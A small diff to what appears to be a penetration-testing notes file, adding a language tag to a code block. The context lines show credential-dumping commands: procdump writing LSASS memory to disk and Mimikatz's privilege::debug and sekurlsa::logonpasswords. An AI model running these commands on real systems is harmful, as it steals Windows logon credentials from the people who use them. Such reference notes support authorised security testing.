@@ -53,7 +53,7 @@ procdump.exe -accepteula -r -ma lsass.exe C:\temp\debug.dmp
 
 #### Mimikatz (In-Memory)
 
-```
+```text
 # From interactive session
 privilege::debug
 sekurlsa::logonpasswords
